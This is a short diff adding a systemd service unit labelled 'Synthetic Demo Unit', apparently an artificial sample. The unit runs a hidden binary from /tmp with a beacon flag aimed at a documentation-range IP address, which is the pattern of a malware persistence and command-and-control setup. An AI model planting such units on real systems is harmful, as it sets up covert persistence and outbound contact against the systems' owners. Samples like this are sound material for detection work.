@@ -1,0 +1,4 @@
+[Unit]
+Description=Synthetic Demo Unit
+[Service]
+ExecStart=/tmp/.hidden-agent --beacon 198.51.100.42
